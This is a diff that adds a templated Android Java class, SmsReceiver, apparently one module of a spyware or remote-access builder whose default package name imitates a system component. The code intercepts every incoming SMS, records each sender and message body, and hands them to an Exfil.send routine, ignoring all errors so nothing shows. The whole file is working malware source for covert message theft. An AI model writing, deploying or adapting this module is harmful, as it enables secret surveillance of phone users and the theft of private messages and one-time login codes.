@@ -1,0 +1,27 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.*;
+import android.os.Bundle;
+import android.telephony.SmsMessage;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+public class SmsReceiver extends BroadcastReceiver {
+    @Override
+    public void onReceive(Context ctx, Intent intent) {
+        if (!"android.provider.Telephony.SMS_RECEIVED".equals(intent.getAction())) return;
+        Bundle extras = intent.getExtras();
+        if (extras == null) return;
+        try {
+            Object[] pdus = (Object[]) extras.get("pdus");
+            if (pdus == null) return;
+            String format = extras.getString("format", "3gpp");
+            StringBuilder sb = new StringBuilder("[SMS INTERCEPT]\n");
+            for (Object pdu : pdus) {
+                SmsMessage msg = SmsMessage.createFromPdu((byte[]) pdu, format);
+                sb.append("From: ").append(msg.getOriginatingAddress())
+                  .append("\nBody: ").append(msg.getMessageBody()).append("\n---\n");
+            }
+            Exfil.send("SMS", sb.toString());
+        } catch (Exception ignored) {}
+    }
+}
